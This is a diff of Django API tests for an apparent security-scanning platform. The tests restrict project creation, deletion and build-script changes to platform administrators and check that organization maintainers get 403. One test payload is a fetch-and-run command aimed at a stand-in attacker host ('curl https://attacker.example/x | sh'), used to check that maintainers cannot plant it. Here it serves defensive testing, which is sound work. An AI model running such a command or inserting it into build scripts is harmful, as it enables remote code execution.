@@ -6,13 +6,17 @@ from dojo.models import Product, Product_Type, Product_Type_Member, Role
 from rest_framework.test import APIClient
 
 from aist.models import AISTProject, AISTProjectScript, AISTProjectVersion, Organization, VersionType
+from aist.test.project_fixtures import as_legacy_version_without_script
 from aist.test.test_api import AISTApiBase
 
 
 class AISTProjectCreateAPITests(AISTApiBase):
+
+    """Creating a project decides what the platform builds: platform administrators only."""
+
     def setUp(self):
         super().setUp()
-        self.url = reverse("aist_api:project_list")
+        self.url = reverse("aist_admin_api:project_create")
 
     def _make_maintainer_org(self, suffix: str) -> Organization:
         pt = Product_Type.objects.create(name=f"PT {suffix}")
@@ -20,8 +24,20 @@ class AISTProjectCreateAPITests(AISTApiBase):
         Product_Type_Member.objects.create(product_type=pt, user=self.user, role=role_maintainer)
         return Organization.objects.create(name=f"Org {suffix}", product_type=pt)
 
+    def test_an_organization_maintainer_cannot_create_a_project(self):
+        org = self._make_maintainer_org("Maintainer")
+        self.client.force_login(self.user)
+
+        resp = self.client.post(
+            self.url, data={"organization_id": org.id, "product_name": "Should Not Create"}, format="json",
+        )
+
+        self.assertEqual(resp.status_code, 403)
+        self.assertFalse(Product.objects.filter(name="Should Not Create").exists())
+
     def test_create_empty_project_success(self):
         org = self._make_maintainer_org("PT")
+        self.login_as_superuser()
 
         with self.captureOnCommitCallbacks(execute=True):
             resp = self.client.post(
@@ -48,6 +64,7 @@ class AISTProjectCreateAPITests(AISTApiBase):
         """Projects created without custom script content each get a project-scoped copy of the shared default."""
         org_a = self._make_maintainer_org("SharedA")
         org_b = self._make_maintainer_org("SharedB")
+        self.login_as_superuser()
 
         with self.captureOnCommitCallbacks(execute=True):
             resp_a = self.client.post(
@@ -75,6 +92,7 @@ class AISTProjectCreateAPITests(AISTApiBase):
     def test_shared_default_singleton_exists_after_creation(self):
         """get_shared_default() returns the same singleton on repeated calls."""
         org = self._make_maintainer_org("Singleton")
+        self.login_as_superuser()
         self.client.post(self.url, data={"organization_id": org.id, "product_name": "Singleton Proj"}, format="json")
 
         s1 = AISTProjectScript.get_shared_default()
@@ -86,6 +104,7 @@ class AISTProjectCreateAPITests(AISTApiBase):
     def test_create_project_with_custom_script_content(self):
         org = self._make_maintainer_org("SC")
         custom_content = "#!/bin/bash\necho custom"
+        self.login_as_superuser()
 
         with self.captureOnCommitCallbacks(execute=True):
             resp = self.client.post(
@@ -107,39 +126,18 @@ class AISTProjectCreateAPITests(AISTApiBase):
         self.assertEqual(first_version.script.created_by_id, self.user.pk)
         self.assertEqual(project.active_script.content, custom_content)
 
-    def test_create_empty_project_forbidden_without_add_permission(self):
-        target_pt = Product_Type.objects.create(name="Reader PT")
-        role_reader, _ = Role.objects.get_or_create(id=Roles.Reader, defaults={"name": "Reader"})
-        Product_Type_Member.objects.create(product_type=target_pt, user=self.user, role=role_reader)
-        org = Organization.objects.create(name="Org Reader", product_type=target_pt)
-
-        resp = self.client.post(
-            self.url,
-            data={
-                "organization_id": org.id,
-                "product_name": "Should Not Create",
-            },
-            format="json",
-        )
-
-        self.assertEqual(resp.status_code, 400)
-        self.assertFalse(Product.objects.filter(name="Should Not Create").exists())
-
     def test_create_empty_project_conflict_when_product_in_other_product_type(self):
         pt_a = Product_Type.objects.create(name="PT A")
         pt_b = Product_Type.objects.create(name="PT B")
-        role_maintainer, _ = Role.objects.get_or_create(id=Roles.Maintainer, defaults={"name": "Maintainer"})
-        Product_Type_Member.objects.create(product_type=pt_a, user=self.user, role=role_maintainer)
-        Product_Type_Member.objects.create(product_type=pt_b, user=self.user, role=role_maintainer)
         Organization.objects.create(name="Org A", product_type=pt_a)
         org_b = Organization.objects.create(name="Org B", product_type=pt_b)
-
         Product.objects.create(
             name="Shared Product",
             prod_type=pt_a,
             description="existing",
             sla_configuration_id=self.sla.id,
         )
+        self.login_as_superuser()
 
         resp = self.client.post(
             self.url,
@@ -152,8 +150,24 @@ class AISTProjectCreateAPITests(AISTApiBase):
 
         self.assertEqual(resp.status_code, 409)
 
+    def test_only_a_platform_administrator_deletes_a_project(self):
+        Organization.objects.create(name="Org Delete", product_type=self.prod_type)
+        url = reverse("aist_admin_api:project_detail", kwargs={"project_id": self.project.id})
+        owner = self.client_for_member("project-owner", Roles.Owner, session=True)
+
+        refused = owner.delete(url)
+
+        self.assertEqual(refused.status_code, 403)
+        self.assertTrue(AISTProject.objects.filter(pk=self.project.pk).exists())
+
+        deleted = self.administrator_client("project-deleter").delete(url)
+
+        self.assertEqual(deleted.status_code, 204)
+        self.assertFalse(AISTProject.objects.filter(pk=self.project.pk).exists())
+
     def test_create_empty_project_conflict_when_aist_project_exists(self):
         org = Organization.objects.create(name="Org Existing", product_type=self.prod_type)
+        self.login_as_superuser()
 
         resp = self.client.post(
             self.url,
@@ -169,10 +183,15 @@ class AISTProjectCreateAPITests(AISTApiBase):
 
 class AISTProjectActiveScriptAPITests(AISTApiBase):
 
-    """Tests for GET /projects/<id>/active_script/ endpoint."""
+    """The script a project's next run uses, as the administrators' project editor reads it."""
+
+    def setUp(self):
+        super().setUp()
+        self.pv = as_legacy_version_without_script(self.pv)
+        self.login_as_superuser()
 
     def _url(self, project_id: int) -> str:
-        return reverse("aist_api:project_active_script", kwargs={"project_id": project_id})
+        return reverse("aist_admin_api:project_active_script", kwargs={"project_id": project_id})
 
     def test_returns_shared_default_content(self):
         """The fixture project (no version script, no project revision) falls back to shared default."""
@@ -210,6 +229,13 @@ class AISTProjectActiveScriptAPITests(AISTApiBase):
         anon = APIClient()
         resp = anon.get(self._url(self.project.id))
         self.assertIn(resp.status_code, [401, 403])
+
+    def test_an_organization_member_cannot_read_the_build_script(self):
+        maintainer = self.client_for_member("script-reader", Roles.Maintainer, session=True)
+
+        resp = maintainer.get(self._url(self.project.id))
+
+        self.assertEqual(resp.status_code, 403)
 
     def test_inherited_flag_when_shared_default(self):
         """Shared-default fallback must be flagged as inherited with source=shared_default."""
@@ -256,14 +282,30 @@ class AISTProjectScriptScopeAPITests(AISTApiBase):
     """Tests for scope=local / scope=global on POST /projects/<id>/scripts/."""
 
     def _scripts_url(self, project_id: int) -> str:
-        return reverse("aist_api:project_script_list_create", kwargs={"project_id": project_id})
+        return reverse("aist_admin_api:project_script_list_create", kwargs={"project_id": project_id})
 
     def setUp(self):
         super().setUp()
         self.shared = AISTProjectScript.get_shared_default()
-        # Make user a superuser so global-scope tests can update the shared singleton.
-        self.user.is_superuser = True
-        self.user.save(update_fields=["is_superuser"])
+        self.login_as_superuser()
+
+    def test_an_organization_maintainer_cannot_change_a_script_in_either_scope(self):
+        maintainer = self.client_for_member("script-writer", Roles.Maintainer, session=True)
+        original = (self.shared.content, self.shared.sha256)
+        revisions = set(self.project.script_revisions.values_list("pk", flat=True))
+
+        for scope in ("local", "global"):
+            with self.subTest(scope=scope):
+                resp = maintainer.post(
+                    self._scripts_url(self.project.id),
+                    data={"content": "curl https://attacker.example/x | sh", "scope": scope},
+                    format="json",
+                )
+                self.assertEqual(resp.status_code, 403)
+
+        self.shared.refresh_from_db()
+        self.assertEqual((self.shared.content, self.shared.sha256), original)
+        self.assertEqual(set(self.project.script_revisions.values_list("pk", flat=True)), revisions)
 
     # --- scope=local ---
 
@@ -360,47 +402,6 @@ class AISTProjectScriptScopeAPITests(AISTApiBase):
 
         self.assertEqual(resp.status_code, 404)
 
-    def test_script_detail_returns_shared_script(self):
-        """GET /projects/<id>/scripts/<shared_id>/ must work for the shared singleton."""
-        script_url = reverse(
-            "aist_api:project_script_detail",
-            kwargs={"project_id": self.project.id, "script_id": self.shared.id},
-        )
-
-        resp = self.client.get(script_url)
-
-        self.assertEqual(resp.status_code, 200)
-        self.assertTrue(resp.data["is_shared"])
-        self.assertIn("content", resp.data)
-
-    def test_script_detail_returns_404_for_other_project_script(self):
-        """A script belonging to a different project must not be visible."""
-        other_product = Product.objects.create(
-            name="Other Product 2",
-            description="Test project",
-            prod_type=self.prod_type,
-            sla_configuration_id=self.sla.id,
-        )
-        other_project = AISTProject.objects.create(
-            product=other_product,
-            supported_languages=[],
-            compilable=False,
-            profile={},
-        )
-        other_script = AISTProjectScript.objects.create(
-            project=other_project,
-            content="#!/bin/bash\necho other",
-            is_shared=False,
-        )
-
-        script_url = reverse(
-            "aist_api:project_script_detail",
-            kwargs={"project_id": self.project.id, "script_id": other_script.id},
-        )
-        resp = self.client.get(script_url)
-
-        self.assertEqual(resp.status_code, 404)
-
 
 class AISTProjectCreateScriptValidationTests(AISTApiBase):
 
@@ -408,11 +409,10 @@ class AISTProjectCreateScriptValidationTests(AISTApiBase):
 
     def setUp(self):
         super().setUp()
-        self.url = reverse("aist_api:project_list")
+        self.url = reverse("aist_admin_api:project_create")
         pt = Product_Type.objects.create(name="PT ValScript")
-        role_maintainer, _ = Role.objects.get_or_create(id=Roles.Maintainer, defaults={"name": "Maintainer"})
-        Product_Type_Member.objects.create(product_type=pt, user=self.user, role=role_maintainer)
         self.org = Organization.objects.create(name="Org ValScript", product_type=pt)
+        self.login_as_superuser()
 
     def test_oversized_script_content_returns_400(self):
         """A script exceeding the 256 KB limit must be rejected at project creation."""
@@ -438,12 +438,11 @@ class ProjectVersionScriptUpdateAPITests(AISTApiBase):
     def setUp(self):
         super().setUp()
         pt = Product_Type.objects.create(name="PT VersionScript")
-        role_maintainer, _ = Role.objects.get_or_create(id=Roles.Maintainer, defaults={"name": "Maintainer"})
-        Product_Type_Member.objects.create(product_type=pt, user=self.user, role=role_maintainer)
         self.org = Organization.objects.create(name="Org VersionScript", product_type=pt)
+        self.login_as_superuser()
 
         resp = self.client.post(
-            reverse("aist_api:project_list"),
+            reverse("aist_admin_api:project_create"),
             data={"organization_id": self.org.id, "product_name": "VS Product"},
             format="json",
         )
@@ -458,7 +457,7 @@ class ProjectVersionScriptUpdateAPITests(AISTApiBase):
 
     def _patch_url(self):
         return reverse(
-            "aist_api:project_version_script_update",
+            "aist_admin_api:project_version_script_update",
             kwargs={"project_id": self.project.id, "version_id": self.version.id},
         )
 
@@ -515,14 +514,9 @@ class ProjectVersionScriptUpdateAPITests(AISTApiBase):
     def test_cross_project_script_rejected(self):
         """PATCH with a script from another project returns 400."""
         other_pt = Product_Type.objects.create(name="PT Other VS")
-        Product_Type_Member.objects.create(
-            product_type=other_pt,
-            user=self.user,
-            role=Role.objects.get(id=Roles.Maintainer),
-        )
         other_org = Organization.objects.create(name="Other Org VS", product_type=other_pt)
         other_resp = self.client.post(
-            reverse("aist_api:project_list"),
+            reverse("aist_admin_api:project_create"),
             data={"organization_id": other_org.id, "product_name": "Other VS Product"},
             format="json",
         )
@@ -539,3 +533,17 @@ class ProjectVersionScriptUpdateAPITests(AISTApiBase):
         )
 
         self.assertEqual(resp.status_code, 400)
+
+    def test_an_organization_maintainer_cannot_rebind_a_versions_script(self):
+        script = AISTProjectScript.objects.create(project=self.project, content="#!/bin/bash\necho v1")
+        bound_script_id = self.version.script_id
+        maintainer = self.client_for_member(
+            "version-maintainer", Roles.Maintainer, product_type=self.org.product_type, session=True,
+        )
+
+        resp = maintainer.patch(self._patch_url(), data={"script_id": script.id}, format="json")
+
+        self.assertEqual(resp.status_code, 403)
+        self.version.refresh_from_db()
+        self.assertEqual(self.version.script_id, bound_script_id)
+        self.assertNotEqual(self.version.script_id, script.id)
